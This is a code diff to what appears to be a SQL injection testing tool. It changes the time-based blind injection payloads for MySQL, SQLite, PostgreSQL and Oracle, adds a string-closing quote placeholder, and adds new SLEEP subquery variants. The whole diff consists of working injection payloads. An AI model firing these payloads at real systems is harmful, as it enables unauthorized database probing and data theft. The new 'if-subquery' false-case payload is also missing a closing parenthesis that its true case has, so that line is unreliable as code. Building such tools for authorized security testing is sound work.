@@ -214,14 +214,20 @@ class MySQL(Dialect):
     def time_pairs(self, delay: int = 3, level: int = 1) -> List[Pair]:
         return [
             Pair("sleep-if",
-                 "{v} AND IF(1=1,SLEEP({d}),0)",
-                 "{v} AND IF(1=2,SLEEP({d}),0)"),
+                 "{v}{q} AND IF(1=1,SLEEP({d}),0)",
+                 "{v}{q} AND IF(1=2,SLEEP({d}),0)"),
             Pair("sleep-and",
-                 "{v} AND SLEEP({d})",
-                 "{v} AND 0"),
+                 "{v}{q} AND SLEEP({d})",
+                 "{v}{q} AND 0"),
+            Pair("sleep-subquery",
+                 "{v}{q} AND (SELECT 1 FROM (SELECT SLEEP({d}))a)",
+                 "{v}{q} AND (SELECT 1 FROM (SELECT 0)a)"),
+            Pair("if-subquery",
+                 "{v}{q} AND (SELECT(1)FROM(SELECT(IF(1=1,SLEEP({d}),0)))a)",
+                 "{v}{q} AND (SELECT(1)FROM(SELECT(IF(1=2,SLEEP({d}),0)))a"),
             Pair("benchmark",
-                 "{v} AND BENCHMARK(2000000,MD5(1))",
-                 "{v} AND 0"),
+                 "{v}{q} AND BENCHMARK(2000000,MD5(1))",
+                 "{v}{q} AND 0"),
         ]
 
 
@@ -233,13 +239,13 @@ class SQLite(Dialect):
         heavy_rows = max(100000, int(delay) * 3000000)
         return [
             Pair("sleep-udf",
-                 "{v} AND CASE WHEN 1=1 THEN SLEEP({d}) ELSE 0 END",
-                 "{v} AND CASE WHEN 1=2 THEN SLEEP({d}) ELSE 0 END"),
+                 "{v}{q} AND CASE WHEN 1=1 THEN SLEEP({d}) ELSE 0 END",
+                 "{v}{q} AND CASE WHEN 1=2 THEN SLEEP({d}) ELSE 0 END"),
             Pair("heavy-query",
-                 "{v} AND CASE WHEN 1=1 THEN (SELECT count(*) FROM (WITH RECURSIVE c(x) "
+                 "{v}{q} AND CASE WHEN 1=1 THEN (SELECT count(*) FROM (WITH RECURSIVE c(x) "
                  "AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<" + str(heavy_rows) +
                  ") SELECT x FROM c)) ELSE 0 END",
-                 "{v} AND CASE WHEN 1=2 THEN (SELECT count(*) FROM (WITH RECURSIVE c(x) "
+                 "{v}{q} AND CASE WHEN 1=2 THEN (SELECT count(*) FROM (WITH RECURSIVE c(x) "
                  "AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<" + str(heavy_rows) +
                  ") SELECT x FROM c)) ELSE 0 END"),
         ]
@@ -253,8 +259,8 @@ class PostgreSQL(Dialect):
     def time_pairs(self, delay: int = 3, level: int = 1) -> List[Pair]:
         return [
             Pair("pg-sleep",
-                 "{v} AND 1=(CASE WHEN 1=1 THEN (SELECT 1 FROM pg_sleep({d})) ELSE 1 END)",
-                 "{v} AND 1=(CASE WHEN 1=2 THEN (SELECT 1 FROM pg_sleep({d})) ELSE 1 END)"),
+                 "{v}{q} AND 1=(CASE WHEN 1=1 THEN (SELECT 1 FROM pg_sleep({d})) ELSE 1 END)",
+                 "{v}{q} AND 1=(CASE WHEN 1=2 THEN (SELECT 1 FROM pg_sleep({d})) ELSE 1 END)"),
         ]
 
 
@@ -280,8 +286,8 @@ class Oracle(Dialect):
     def time_pairs(self, delay: int = 3, level: int = 1) -> List[Pair]:
         return [
             Pair("dbms-pipe",
-                 "{v} AND 1=CASE WHEN 1=1 THEN dbms_pipe.receive_message(('a'),{d}) ELSE 1 END",
-                 "{v} AND 1=CASE WHEN 1=2 THEN dbms_pipe.receive_message(('a'),{d}) ELSE 1 END"),
+                 "{v}{q} AND 1=CASE WHEN 1=1 THEN dbms_pipe.receive_message(('a'),{d}) ELSE 1 END",
+                 "{v}{q} AND 1=CASE WHEN 1=2 THEN dbms_pipe.receive_message(('a'),{d}) ELSE 1 END"),
         ]
 
 
